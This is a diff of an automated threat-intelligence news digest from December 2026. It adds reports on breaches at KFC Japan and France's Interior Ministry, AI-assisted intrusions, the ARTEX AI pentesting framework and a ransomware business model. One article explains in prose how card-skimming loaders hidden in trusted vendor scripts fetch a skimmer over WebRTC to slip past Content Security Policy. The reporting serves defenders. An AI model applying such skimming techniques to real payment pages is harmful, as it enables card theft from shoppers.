@@ -1,11 +1,415 @@
-# CI Overwatch digest: 2026-12-24 21:40 PHT
-447 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-25 03:55 PHT
+438 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (447)
+## Attacks, Breaches & Threat Intel (438)
 ### [(VIRTUAL EVENT) Know Your Attack Surface: Getting Ahead of Cyber Threats](https://www.darkreading.com/events/virtual-event-know-your-attack-surface-getting-ahead-of-cyber-threats)
 2027-02-09 · Dark Reading
 Evidence: press · single source · no text
+
+### [KFC Japan Data Breach May Expose Personal Information of 17.45 Million Users](https://securityaffairs.com/206366/uncategorized/kfc-japan-data-breach-may-expose-personal-information-of-17-45-million-users.html)
+2026-12-24 · Security Affairs
+Evidence: press · single source · full text
+
+> Attackers also carried out operations to extract customer data, which the company discovered the following day
+
+KFC Japan warns that a data breach at a cloud provider may have exposed personal information of up to 17.45 million app members.
+
+KFC Japan has disclosed a data breach involving a cloud-based analytics service run by an external provider. The incident may have exposed personal information belonging to as many as 17.45 million members of the company’s mobile app, although KFC says this figure represents the population under investigation, not the confirmed number of victims.
+
+“We have recently discovered that unauthorized access by a third party occurred to a cloud-based data analysis service provided by an external vendor that we use, and that some of our customers’ personal information may have been leaked.” reads the incident notice published by the company. “We sincerely apologize for the great concern and inconvenience this has caused to our customers and all parties involved. We would like to inform you of the details we have discovered so far and our response as follows.”
+
+The company said the unauthorized access took place on December 18, 2026. Attackers also carried out operations to extract customer data, which the company discovered the following day.
+
+The data potentially accessed includes membership numbers, names, phone numbers and dates of birth. Some customers’ email addresses may also have been exposed, along with KFC prepaid card numbers and PINs. The information may also include IDs linked to external services, such as Ponta and V Member accounts.
+
+KFC says it doesn’t store credit card details, so this information wasn’t exposed. The app also uses email-based authentication and doesn’t store login passwords.
+
+The breach may extend beyond customers. KFC is investigating whether attackers also accessed employees’ personal information and is still working to establish the scope of the incident.
+
+The company says it blocked the access route in cooperation with its cloud service provider and suspended some KFC prepaid card functions because of the risk of fraudulent use. It has also notified Japan’s Personal Information Protection Commission and contacted relevant organizations.
+
+“After becoming aware of this matter, we have worked with the service provider to block the unauthorized access route and take measures to prevent further damage, and we are also investigating to identify the scope of the impact.” continues the notice. “In addition, considering the possibility of fraudulent use of KFC cards (prepaid cards), we have already suspended some functions.”
+
+KFC says customers can continue using the app to place orders, make online reservations and collect Christmas bookings in stores. The company warns customers to watch out for fake calls, text messages and emails pretending to come from KFC or its partners. It says it will never ask customers to provide their PINs, passwords or credit card details by phone, SMS or email.
+
+“Please be careful of suspicious phone calls, SMS messages, emails, etc. that impersonate our company or related services. Please refrain from accessing suspicious URLs, opening attachments, or entering personal information. We will never ask for your PIN, password, or credit card information by phone, SMS, email, etc.” the company warns. “Please note that you can use the KFC app to order, make online reservations, and pick up Christmas reservations at the store as usual.”
+
+The company hasn’t confirmed how many people were affected or whether the stolen information has been misused. It will continue investigating with the service provider and other relevant parties, and says it may contact affected customers once it has established the full impact. Customers who spot unauthorized activity involving their KFC cards or other services are advised to contact the company’s support team.
+
+The disclosure comes just before Christmas Eve, traditionally one of KFC Japan’s busiest days of the year. For now, the company says its app and restaurant services remain available, but customers should be alert to phishing attempts that could exploit the exposed information.
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, KFC Japan)
+
+### [How Hackers Are Stealing Your Deepest Secrets and AI is Helping](https://databreaches.net/2026/12/24/how-hackers-are-stealing-your-deepest-secrets-and-ai-is-helping/)
+2026-12-24 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> analyzed troves of data and found the most sensitive information: financials, employee files and thousands of medical records, including photos of naked patients
+
+Tawnell D. Hobbs, Danielle Ivory, and Yanan Sun report: In June, a group of international cybercriminals unleashed an artificial intelligence agent on a small hospital in rural Missouri. The A.I. analyzed troves of data and found the most sensitive information: financials, employee files and thousands of medical records, including photos of naked patients. The hackers,...
+
+### [Singapore Health Group Investigates Cyberattack](https://databreaches.net/2026/12/24/singapore-health-group-investigates-cyberattack/)
+2026-12-24 · Databreaches.net
+Evidence: press · single source · excerpt only
+
+> Simon Yoon reports: Singapore public health care group NHG Health and national health technology agency Synapxe are investigating a cyberattack that may have involved artificial...
+
+Simon Yoon reports: Singapore public health care group NHG Health and national health technology agency Synapxe are investigating a cyberattack that may have involved artificial intelligence tools and allowed unauthorized access to information belonging to about 1.1 million people. The information potentially accessed includes names, contact details, national identification numbers, ages and administrative codes associated...
+
+### [Attackers ‘sacrificing stealth for speed’ by using noisy ARTEX in AI-powered attacks](https://www.csoonline.com/article/4265172/attackers-sacrificing-stealth-for-speed-by-using-noisy-artex-in-ai-powered-attacks.html)
+2026-12-24 · CSO Online
+Evidence: press · single source · full text
+
+> Machines in the virtual environments were set up with a variety of typical configurations found in real environments, and each was fitted with the SentinelOne Agent in detect-...
+
+ARTEX, the AI-powered framework linked to attacks on organizations globally, may be less dangerous than its fearsome reputation suggests, according to recent research.
+
+ARTEX is an open-source pentesting framework that works with whichever LLM the operator selects. Its developer pulled its public repositories in October following its use in attacks on South Korean financial institutions, but forks continue to circulate.
+
+Test against delivery
+
+Security research lab Incalmo took a look at the pentesting tool’s effectiveness in attacks compared to that of ones only using AI models.
+
+In attacks on seven test networks that were modelled on real enterprise environments, ARTEX completed about 20% of its goals, such as stealing data and installing malware, compared with 37% for the same AI models working alone without the pentesting framework. It also cost almost twice as much to run ($54 against $30).
+
+Those networks included three on premises Linux networks and four Windows Active Directory networks, each with nine to 25 machines. Machines in the virtual environments were set up with a variety of typical configurations found in real environments, and each was fitted with the SentinelOne Agent in detect-only mode, so alerts were recorded but attack chains were not interrupted.
+
+Two leading closed frontier models and two open-weight models were run with ARTEX, then the same AI models were run without ARTEX and the results compared over three sets of three hour runs, with no token limits in all cases.
+
+ARTEX triggered about 26 warnings from SentinelOne on each computer it broke into, making it easy for defenders to spot. The AI models working alone triggered about three alerts.
+
+SentinelOne said that the tests offer evidence that the AI models behind tools like ARTEX are more dangerous than the pentesting framework itself.
+
+“Real-world campaigns show ARTEX works for what it was built to do: breaking in through exposed web applications, APIs and leaked secrets, cheaply and at machine speed,” the company concludes.
+
+It also notes that in real world campaigns, attacks typically turned to other tools (such as the vshell and AdaptixC2 remote-access tools or the BLOODALCHEMY backdoor) once they were inside networks.
+
+Rogues gallery
+
+Frameworks such as ARTEX are only one part of today’s attacker’s toolkit. Separate reports by Flashpoint and Google Threat Intelligence both warn that cyber-criminals and state-linked actors are using multiple AI-based autonomous multi-agent frameworks in real attacks.
+
+In fact, ARTEX is only one of a broader proliferation of 45 AI-enabled intrusion tools including Cairn (a tool linked to intrusions at semiconductor and defence organizations), and CyberStrikeAI and PentAGI (blamed for hacks against financial organisations), Flashpoint warns.
+
+But although multiple antagonists are at play, ARTEX still stands out as the big bad and therefore worthy of close scrutiny, particularly since it has served as the main vector in many China-nexus campaigns over recent months.
+
+Automated frameworks are ‘noisy’
+
+Independent security experts quizzed on the effectiveness of ARTEX by CSO said that even though the AI-powered pentesting framework is noisy, it can succeed because it works faster than defenders can be alerted and respond.
+
+“Using tools like this [ARTEX] might trigger detections, but if they arrive with such a high volume and operate so quickly, the defending organization on the other end may simply get outpaced and overwhelmed by the attack”, said Justin Kohler, chief product officer at security tools vendor SpecterOps.
+
+He added that, for decades, adversary tradecraft has been automated in scripts and hacking tools. ARTEX adds speed but fails to change this dynamic because of the absence of any “new and novel tradecraft being exploited.”
+
+And Pieter Arntz, senior threat researcher at Malwarebytes, argued that while Incalmo’s findings support a rather narrow claim: ARTEX performs poorly once it is inside an instrumented network, “they don’t support the broader claim that ARTEX is less dangerous than its reputation suggests.”
+
+ARTEX is built to break in through exposed web applications, APIs and leaked secrets, Arntz pointed out. “It has been linked to real breaches, including at South Korean financial institutions, and at least five state-aligned and financially motivated actors have used it.”
+
+But ARTEX is no better a post-compromise attacker than the AI models behind it, and defenders are likely to see it, he said, noting, “that doesn’t make it harmless, because it is still an effective, cheap way to get in.”
+
+That said, he concluded: “Patching exposed applications, rotating leaked secrets and running behavioural detection on endpoints matter more than the ARTEX name, which attackers can swap out for another framework.”
+
+Responses need to be at machine speed
+
+In addition, Dray Agha, senior manager of tactical response at managed detection and response firm Huntress, pointed out, “automated frameworks tend to follow rigid patterns that generate a lot of noise, which gives defenders a clear chance to spot and stop them early.” Huntress said it has responded to “hundreds” of AI-powered over the last three months.
+
+Agha warned that attackers will keep refining these tools and pairing them with standard models that are already quieter and cheaper to run. In the meantime, attackers are getting ahead of defensive responses by sacrificing stealth for speed.
+
+That means, Agha said, “defenders must ensure their response time is at machine speed, not human speed.”
+
+### [Cyberattack on France’s Interior Ministry Exposes Sensitive Police Data](https://securityaffairs.com/206335/data-breach/cyberattack-on-frances-interior-ministry-exposes-sensitive-police-data.html)
+2026-12-24 · Security Affairs
+Evidence: press · single source · full text
+
+> France’s Interior Ministry confirms a cyberattack exposed police email accounts and access codes, allowing attackers to reach sensitive files
+
+France’s Interior Ministry confirms a cyberattack exposed police email accounts and access codes, allowing attackers to reach sensitive files.
+
+France’s Interior Ministry has confirmed a cyberattack that gave attackers access to files used by the police. Interior Minister Laurent Nuñez said the attack targeted email accounts at the Place Beauvau ministry, which employs nearly 300,000 people, and went on for several days. He confirmed the breach during a radio and TV interview on Wednesday, a few days after the incident.
+
+Nuñez confirmed the attack and said the authorities were investigating.
+
+“We were the target of a malicious intrusion a few days ago,” Nuñez said in an interview with Franceinfo. A judicial investigation is under way “to find the perpetrator very quickly.”
+
+The attack method was relatively simple. According to the minister, attackers accessed “certain professional email inboxes” and obtained access codes. They used these codes to reach sensitive files, including the Criminal Records Processing System (TAJ) and the Wanted Persons File (FPR). The TAJ contains information about people involved in criminal cases, while the FPR lists people wanted by the police.
+
+The scope of the data breach is still unclear.
+
+“We don’t yet know the extent of the compromise. To date, a few dozen files may have been removed from the system.” Nuñez added.
+
+Nuñez also could not say whether the breach would affect police investigations. However, he insisted that it did not put the lives of French citizens at risk. The ministry has received no ransom demand. This makes a typical ransomware attack less likely, but it does not reveal what the attackers were after.
+
+He also couldn’t say whether the breach will damage investigations, though he insisted it doesn’t endanger the lives of French citizens. No ransom demand has arrived. That points away from the usual extortion pattern, but it doesn’t say what the attackers wanted.
+
+“Nuñez said he could “absolutely not say whether this will compromise investigations or not,” but insisted “it does not endanger the lives of our compatriots.” No ransom demand had been received, the minister said.” EuroNews reports. “The minister attributed the intrusion to “carelessness” despite regular reminders about security procedures. “All it takes is a few individuals who don’t respect these rules,” he said.”
+
+A ministry of nearly 300,000 people can prove his point with a handful of weak habits.
+
+The story broke the week before. BFMTV reported that the ministry had spotted suspicious activity on its email servers. A group of hackers then claimed, without offering proof, that it had taken data on more than 16 million people from police files. France’s Anti-Cybercrime Office, OFAC, is leading the investigation.
+
+Nuñez rejected the claim outright, and he said the ministry followed the legal steps. The ministry also reported the incident to France’s data protection authority, CNIL, and launched an internal investigation.
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, France’s Interior Ministry)
+
+### [Hackers Plant Card-Skimming Loaders on 300+ Payment Pages, Including Tax and Social Security Portals](https://thehackernews.com/2026/12/hackers-plant-card-skimming-loaders-on.html)
+2026-12-24 · The Hacker News
+Evidence: press · single source · full text
+
+> The first wave identified so far dates back last month, when Guardio documented a campaign known as PaperCut in which attackers modified a shared checkout form hosted by Payway,...
+
+The card stealer that was discovered last month on dozens of U.S. newspaper checkout pages has been identified as a single deployment that's part of a much broader operation that spans more than 300 payment pages in eight countries.
+
+Guardio Labs, which shared its findings with The Hacker News ahead of publication, said the payment pages are associated with portals for parking fines, utility bills, county property taxes, social security, prison phone credits, ticketing, and a platform behind over 220 furniture stores.
+
+The operation has been codenamed PartyLine. Some aspects of the campaign overlap with a recent string of findings from Reflectiz, Report URI, Source Defense, Jscrambler, and Sansec over the past week.
+
+The first wave identified so far dates back last month, when Guardio documented a campaign known as PaperCut in which attackers modified a shared checkout form hosted by Payway, a payment processor, to serve a skimmer on about 80 U.S. newspaper websites, including the Boston Herald, the Denver Post and the New York Daily News.
+
+Specifically, it adds a <script> tag pointing to a JavaScript loader hosted on GitHub that's delivered via jsDelivr. The loader is designed to retrieve a skimmer over a WebRTC data channel on UDP port 40000 and execute it.
+
+Although the malicious line of code was removed on November 19, 2026, the operation has continued unabated, steadily expanding in scope by leveraging different methods.
+
+In other cases, the malicious code is disguised as Vue, jQuery, and Bootstrap, or appended to UserWay's accessibility widget located at "cdn.userway.org/widget.js." The WebRTC-based mechanism has since been detected across other popular sites, including Lowe's and Spectrum.
+
+"On UserWay, the code was disguised as a page-speed library and used the same name as UserWay's own script: widget.js," Source Defense said.
+
+"It opened a WebRTC connection, the browser technology behind live chat and video calls, and bounced everything through relay servers so the browser never talked to the attacker directly. The skimmer had no web address and didn't appear as a normal web request, so web traffic tools and Content Security Policies might miss it."
+
+Some of the other channels through which the skimmers have been propagated are follows -
+
+Adding malicious code to the jQuery file that RenCommerce serves to its furniture stores that loads a card skimmer at checkout to steal card details when shoppers hover over the "Place order" button, even if they don't click.
+
+Adding malicious code to a JavaScript file ("d1a1ru1oi5ki3f.cloudfront[.]net/js/app.js") that ArrowPOS serves to about 290 store ordering pages, including including Rosati's Pizza, Snappy Tomato, Guido's, Cassano's, Pizza Joe's, that loads a skimmer at checkout.
+
+Dutch e-commerce security company Sansec, which is tracking the threat actor behind some of these attacks under the moniker QuickFetch, has revealed that the attackers have compromised third-party scripts used by DigiCert and Barnes & Noble to plant a credit card skimmer. The group is assessed to be active since at least June 2026.
+
+"A short line of code loads a script from a server that is named after the victim or imitates one of its files," Sansec said. "This script, the loader, checks the page address. It does nothing unless the shopper is on a checkout page of the targeted store."
+
+Like other cases, the loader opens a WebRTC connection to the attacker's server and uses the channel to send the skimmer and send the harvested card details in encrypted form. Other software vendors, retailers, and ticket sellers that have been ensnared in the net include Fandango, Gap, UWorld, SeatEngine, Boletia, Hawaiian Bros, SeatEngine, and The Children's Place.
+
+As recently as this week, QuickFetch has been observed being delivered via Clarip's content delivery network (CDN) and Australian retailer Supré.
+
+"The Supré skimmer uses the same RSA public key as skimmers we found targeting Lowe's, SeatEngine, Chef Works and Kühl," Report URI researcher Scott Helme said. "It hides the real Adyen card fields, overlays fakes, then sends your card details out over WebRTC."
+
+According to data from Report URI, 11 malicious JavaScript loaders have been identified across nine GitHub accounts. These malicious loaders have been collectively requested more than 1.06 million times in the last 30 days.
+
+Guardio's own statistics reveal more than 1.69 million requests for the loader between November 10 and December 18, 2026.
+
+"The loader sleeps until a card field such as #cvv appears, then dials the server, on UDP port 40000 in all but the newest build," Yuval Barkan, Vice President of Research and Innovation at Guardio, said. "The server checks the page, the IP address and the browser before it sends anything."
+
+"On the PaperCut checkouts we captured what it sends: a 2.7 KB stealer that takes the card number, expiry and CVV, plus name, email, phone and address when the form asks for them, the moment the shopper's pointer reaches the pay button."
+
+Barkan told The Hacker News that QuickFetch and PartyLine are two distinct threat clusters, while sharing the same playbook of distributing a card stealer over WebRTC by adding a single line of code to a file that's already trusted by the victim, typically either in a vendor's script or a cloud storage bucket.
+
+"They share the idea, a card stealer delivered over WebRTC so it never sits in a file and slips past Content Security Policy, but not the code, the keys or the servers," Barkan said. "PartyLine's loader hard-codes its server's IP address and needs no web request at all."
+
+"QuickFetch sets up its connection through its own domains and relay servers and encrypts the cards with a fixed RSA key. PartyLine is served from GitHub through jsDelivr and from county storage buckets. QuickFetch runs from look-alike domains it registers in batches."
+
+Interestingly, the two operations overlap on some victims, such as Alkosto, which had the PartyLine loader run on its checkout page in November and December 2026.
+
+"Two separate crews going after the same checkouts tells you this technique is spreading, not that it is one group," Barkan said. "For defenders the lesson is the same either way: a checkout page has no reason to open a WebRTC connection. If yours does, treat it as an incident."
+
+Users who run a payment page are advised to search for the injector, check the libraries they host, monitor for WebRTC connections, review the scripts loaded across the website, pin and verify dependencies, avoid broad permissions in the content security policy (CSP), and restrict dynamic code execution.
+
+(The story was updated after publication to include additional insights from Guardio Labs.)
+
+### [ThreatsDay: Signal Tip Line Hijack, Malicious AI Model Repo, 83-Country Botnet and 17 More Stories](https://thehackernews.com/2026/12/threatsday-signal-tip-line-hijack.html)
+2026-12-24 · The Hacker News
+Evidence: press · single source · full text
+
+> "The attackers had taken advantage of a vulnerability in how usernames are handled in the Signal encrypted messaging application to claim the username of The Intercept's tip...
+
+Espionage targets journalists
+
+Suspected China-Linked Hackers Breach The Intercept's Signal Tip Line
+
+The confidential Signal tip line of The Intercept, a U.S. news website that focuses on national security stories, was hijacked by suspected Chinese state-affiliated hackers, according to an investigation by the Hewa Network. The hijack took place in June 2026, Drop Site News revealed around that time. "The attackers had taken advantage of a vulnerability in how usernames are handled in the Signal encrypted messaging application to claim the username of The Intercept's tip line and associate it with an account under their control," the investigative journalism outlet said. Hewa sent a message to the compromised line, claiming to offer classified documents, and communicated with the people on the other end for several weeks, confirming that the people operated during normal office hours in mainland China. Reports from Hewa arranged for a "dead drop" in London and deposited a bag containing a hard drive secretly rigged with a GPS tracker. An operative collected the bag and took it to a residential address in East London. The Hewa team then published a fabricated news article on a website they created, publishing pictures of the bag being retrieved, and sent a link to the article to the compromised Signal account, expressing concerns about their cover being blown. The data collected from devices that visited the link allowed Hewa to detect system language and time zone pointing to a Chinese origin, including a smartphone model sold almost exclusively in mainland China. In response to the incident, The Intercept has switched to the new tipline Theintercept_tips.01. "The assembled datapoints [...] point to a well-resourced international operation coordinated from mainland China by Chinese speakers using infrastructure and tools favored by Chinese state-affiliated actors and employing tactics which are commonplace for intelligence operations," Hewa said. "The operation had no apparent financial motive, but instead was interested in obtaining Western intelligence documents through targeting U.S. journalists."
+
+### [KFC Japan warns of data breach affecting up to 17.45 million customers](https://www.bleepingcomputer.com/news/security/kfc-japan-warns-of-data-breach-affecting-up-to-1745-million-customers/)
+2026-12-24 · Bleeping Computer
+Evidence: press · 3 sources · full text
+
+> The incident occurred last Friday and was discovered the following day, after the partner identified unauthorized data extraction operations targeting customers’ details
+
+KFC Japan disclosed that hackers breached a third-party cloud-based data analytics service used by the company, exposing personal information belonging to KFC app users.
+
+The incident occurred last Friday and was discovered the following day, after the partner identified unauthorized data extraction operations targeting customers’ details.
+
+The number of impacted customers has yet to be determined, but KFC Japan says that its app has approximately 17.45 million users.
+
+KFC Japan says that the breach may have resulted "in the leak of some of our customers’ personal information."
+
+"On December 18, 2026, it was discovered that unauthorized access by a third party occurred to the service in question, and unauthorized data extraction operations were carried out on customers' personal information," the company says.
+
+Based on the investigation results so far, potentially compromised details of up to 17.45 million customers and employees include the following data types:
+
+Membership numbers
+
+Full names
+
+Telephone numbers
+
+Dates of birth
+
+Email addresses
+
+KFC card numbers
+
+Personal identification numbers
+
+Information linking accounts to external services
+
+The company noted that no financial information was at risk because it does not store credit card numbers. It also said that the KFC app uses email-based authentication, indicating that no account passwords could have been exposed.
+
+KFC Japan (Kentucky Fried Chicken Japan, Ltd.) operates the KFC restaurant chain in Japan under a master franchise agreement with Yum! Brands.
+
+The company operates 1,335 restaurants across all 47 Japanese prefectures, making it KFC's third-largest national market.
+
+The data breach disclosure comes just ahead of KFC Japan's busiest day of the year, Christmas Eve, as eating Kentucky Fried Chicken has been a popular Christmas tradition in Japan since the 1970s.
+
+In response to the incident, the company blocked the unauthorized access route, suspended certain prepaid card functions, and reported the incident to Japan’s Personal Information Protection Commission.
+
+KFC app orders, online reservations, and in-store pickups continue to operate normally, and the company said it’s safe to use its services as usual.
+
+Customers are advised to be cautious of suspicious communications, avoid clicking URLs or opening attachments, and contact its customer support line if they identify unauthorized account activity or KFC Card charges.
+
+Last month, McDonald's Japan also disclosed a data breach in which hackers accessed a database containing sensitive information about registered members, including location data, IP addresses, and purchase history.
+
+In October, Burger King Japan suffered a major data breach in which attackers compromised a server hosting 11.2 million customer records.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Insurance giant Sompo warns of breach exposing 27.6 million records
+
+New Balance Japan suffers breach exposing 3.7 million customer records
+
+Casio says Yotpo breach exposed 1.35 million customer records
+
+Luxury watchmaker OMEGA discloses data breach impacting customers
+
+Hackers steal data of 1.6 million SBC Medical Group customers
+
+### [Ransomware as a Business Model: Inside the Cybercrime Economy](https://blog.checkpoint.com/security/ransomware-as-a-business-model-inside-the-cybercrime-economy/)
+2026-12-24 · Check Point Blog · Check Point
+Evidence: first-party · single source · full text
+
+> The objective is to identify where usable access, attacker capability, and business impact could come together
+
+A ransomware demand carries a name, a deadline, and a price. It rarely reveals everyone expecting to profit from the intrusion.
+
+The group demanding payment may have supplied the software and extortion infrastructure. Another participant may have compromised the network, while someone else sold the access that made the attack possible. Each can earn money without managing the entire operation.
+
+This division of labor helps ransomware businesses scale. It also explains why preventing an attack requires attention well before encryption begins.
+
+The business depends on turning access into leverage. Understanding those dependencies helps security teams identify the exposures that make each stage possible.
+
+One Attack, Several Sources of Income
+
+Ransomware-as-a-service allows operators and affiliates to divide responsibilities and share revenue.
+
+Operators maintain capabilities such as encryption software, management panels, negotiation portals, and data leak sites. Affiliates conduct intrusions using that platform. Supporting specialists can supply access, infrastructure, or services that neither party wants to develop independently.
+
+Participant
+
+Role in the business
+
+Ransomware operators
+
+Develop and maintain the platform and extortion infrastructure in exchange for a share of proceeds.
+
+Affiliates
+
+Conduct intrusions, expand access, steal data, and deploy ransomware.
+
+Initial access brokers
+
+Sell footholds into compromised organizations.
+
+Infrastructure and tooling providers
+
+Supply hosting, malware delivery, storage, or other operational capabilities.
+
+Negotiation and payment specialists
+
+Support extortion discussions or the movement of criminal proceeds.
+
+These roles are flexible. Affiliates can obtain access themselves, and operators can participate directly in intrusions. Legitimate services can also be abused without their providers knowingly supporting criminal activity.
+
+The economic advantage is specialization. An affiliate can purchase a starting point and concentrate on the intrusion. An operator can earn revenue from multiple affiliates rather than personally attacking every victim.
+
+A Revenue Split Reveals the Model
+
+Leaked material examined in a 2026 ransomware analysis provides a view inside The Gentlemen operation. It described a 90/10 affiliate/operator revenue split, with independent affiliates conducting intrusion work while the core maintained the platform.
+
+The analysis also identified an access pipeline involving a broker, virtual private network scanning, and credential brute-forcing. The operation combined purchased access with capabilities it maintained itself.
+
+That combination creates flexibility. A criminal business does not need to rely on one entry method or build every capability internally. It can source an input, recruit a partner, or develop a missing function.
+
+For an organization, this means an exposed service or compromised account may become useful to several participants. Closing the first entry point may be insufficient if another participant has already established additional access.
+
+How a Foothold Becomes a Payment Opportunity
+
+Consider an illustrative intrusion beginning with credentials stolen from an employee’s device.
+
+A broker establishes that the credentials provide corporate access and sells the foothold. An affiliate purchases it because entering the environment independently would require additional time and effort.
+
+What happens next depends on the access available. Excessive privileges may allow the affiliate to reach administrative systems. Weak separation between environments may expose sensitive repositories or backup infrastructure. Data theft creates leverage, while encryption can add operational pressure.
+
+The operator supplies capabilities for deploying ransomware and managing the extortion process. A payment, if made, is divided according to the arrangement.
+
+Each stage builds on conditions the organization can investigate: compromised identities, unnecessary permissions, reachable systems, exploitable weaknesses, and gaps in protection.
+
+The relationship between those conditions determines how far an initial compromise can develop.
+
+The Infrastructure Can Survive a New Name
+
+Ransomware capabilities can also extend across brands.
+
+DragonForce’s white-label model, announced in 2025, allowed affiliates to use its infrastructure while operating under their own names. Encryption tools, negotiation capabilities, and victim-management functions could support activity presented under different identities.
+
+A new brand therefore does not necessarily represent an entirely new operation. Affiliates can retain skills, access, and relationships when they change partners.
+
+This makes behavior and infrastructure important to threat intelligence. Following targeted technologies, intrusion methods, and operational connections can help maintain visibility when names change.
+
+The same exposed service remains exploitable regardless of which ransomware platform an affiliate chooses.
+
+Extortion Depends on What the Attacker Can Reach
+
+The commercial value of access grows when it reaches something consequential.
+
+An account confined to a limited service offers a different opportunity from one that can access customer records, administrative tools, and backups. Restoring encrypted systems may reduce disruption while leaving stolen information available for extortion.
+
+Exposure assessment therefore needs to look beyond the point of entry. Security teams need to understand what an intruder could reach next and whether the controls expected to stop that movement are effective.
+
+Threat intelligence makes those assessments more specific. Evidence that an affiliate targets a deployed technology can prompt reassessment. Leaked credentials can trigger checks on account status and permissions. Infrastructure associated with an operation can support investigation of relevant connections.
+
+These signals require corroboration. An access advertisement remains a seller’s claim, and a connection to shared infrastructure does not establish compromise by itself.
+
+Disrupting the Business Behind the Attack
+
+Understanding ransomware’s business model gives security teams a practical way to connect external activity with internal exposure. The objective is to identify where usable access, attacker capability, and business impact could come together.
+
+Check Point Exposure Management brings threat intelligence together with asset, identity, vulnerability, and security control context. It helps teams prioritize relevant exposures, validate exploitability, and coordinate safe remediation through existing technologies.
+
+That context supports action before the ransom demand: restricting compromised access, addressing exploitable systems, and strengthening relevant protections. Where an intrusion is already suspected, investigation and containment must also address access attackers may retain.
+
+Schedule a demo to see how Check Point Exposure Management turns threat intelligence into prioritized action.
 
 ### [ScyllaDB Cloud Breach Exposes Customer Data and Source Code](https://www.securityweek.com/scylladb-cloud-breach-exposes-customer-data-and-source-code/)
 2026-12-24 · SecurityWeek
@@ -2323,19 +2727,11 @@ IANS reports that a new group known as WhiteArmor launched a cyberattack against
 
 ### [Sompo Japan warns of potential data breach affecting 27.6 million customer records](https://databreaches.net/2026/12/23/sompo-japan-warns-of-potential-data-breach-affecting-27-6-million-customer-records/)
 2026-12-23 · Databreaches.net
-Evidence: press · single source · excerpt only
+Evidence: press · 3 sources · excerpt only
 
 > Intelligent CISO reports: Sompo Japan Insurance is investigating the potential exposure of millions of customer records following a cybersecurity incident involving third-party...
 
 Intelligent CISO reports: Sompo Japan Insurance is investigating the potential exposure of millions of customer records following a cybersecurity incident involving third-party service provider Scala Communications. In an official statement issued on December 21, the Japanese insurer provided an update on its investigation into unauthorised access to servers hosting a survey platform operated by Scala...
-
-### [Ivanti shuts down ITSM cloud services after AI-driven cyberattack](https://databreaches.net/2026/12/23/ivanti-shuts-down-itsm-cloud-services-after-ai-driven-cyberattack/)
-2026-12-23 · Databreaches.net
-Evidence: press · 2 sources · excerpt only
-
-> Sergiu Gatlan reports: Ivanti suspended all IT Service Management (ITSM) cloud environments on Monday to respond to an AI-powered cyberattack that first affected the Washington...
-
-Sergiu Gatlan reports: Ivanti suspended all IT Service Management (ITSM) cloud environments on Monday to respond to an AI-powered cyberattack that first affected the Washington (WAZ) data center region. After Ivanti implemented earlier restrictions (including VPN/service lockouts and access limits) to contain the attack first detected on Thursday, the malicious activity spread to other environments...
 
 ### [Redis Confirms Stolen Credentials Were Used to Gain Unauthorized Access After Breach](https://thehackernews.com/2026/12/redis-confirms-stolen-credentials-were.html)
 2026-12-23 · The Hacker News
@@ -5163,14 +5559,6 @@ Rehearse response in hours, not days. Decide in advance who can revoke tokens, d
 
 Fortinet customers have coverage across this attack chain, as set out in the FortiGuard Threat Signal:
 
-### [USPS confirms cyberattack after ‘The Cabal’ claims data theft](https://databreaches.net/2026/12/22/usps-confirms-cyberattack-after-the-cabal-claims-data-theft/)
-2026-12-22 · Databreaches.net
-Evidence: press · 2 sources · excerpt only
-
-> Lawrence Abrams reports: The United States Postal Service (USPS) has confirmed a cybersecurity incident after a data theft extortion group known as The Cabal claimed to have...
-
-Lawrence Abrams reports: The United States Postal Service (USPS) has confirmed a cybersecurity incident after a data theft extortion group known as The Cabal claimed to have stolen customer, employee, and financial data from the agency. In a statement to BleepingComputer, USPS said the incident had been contained, and its systems remain operational during the...
-
 ### [CyberheistNews Vol 16 #50 Cyber Attacks Are Suddenly Everywhere And CEOs Freak Out](https://blog.knowbe4.com/cyberheistnews-vol-16-50-cyber-attacks-are-suddenly-everywhere-and-ceos-freak-out)
 2026-12-22 · KnowBe4 Blog
 Evidence: first-party · 10 sources · full text
@@ -5472,36 +5860,6 @@ The "i" and number scheme used for the throwaway branch names (e.g., "i77892-pro
 In a report published earlier this month, ReliaQuest revealed how this "huntable naming pattern" left on target systems can be a signal for detecting ARTEX activity.
 
 "The people reusing ARTEX's code have changed it quickly, and some now deliberately remove the identifiers that defenders search for," ReliaQuest said. "Yet every fork we checked kept the instruction behind the AI's habit of naming files after an intent number. This makes the naming pattern a more reliable hunting lead than a tool name or user agent."
-
-### [My New Book is out! THE CYBERCRIME FACTORY: The New Illegal Industry at the Crossroads of Cybercrime, Geopolitics and Artificial Intelligence](https://securityaffairs.com/206181/cyber-crime/my-new-book-is-out-the-cybercrime-factory-the-new-illegal-industry-at-the-crossroads-of-cybercrime-geopolitics-and-artificial-intelligence.html)
-2026-12-22 · Security Affairs
-Evidence: press · single source · full text
-
-> My new book explores the cybercrime industry, its links to geopolitics and AI, and the global threat it poses to our society
-
-My new book explores the cybercrime industry, its links to geopolitics and AI, and the global threat it poses to our society.
-
-I’m pleased to announce the release of my new book, The Cybercrime Factory: The New Illegal Industry at the Crossroads of Cybercrime, Geopolitics and Artificial Intelligence.
-
-Cybercrime is no longer just about hackers breaking into computer systems. It has become a global industry, with its own markets, suppliers, customers, business models and financial networks. It increasingly intersects with geopolitics, hybrid warfare and artificial intelligence, creating new challenges for governments, businesses and society.
-
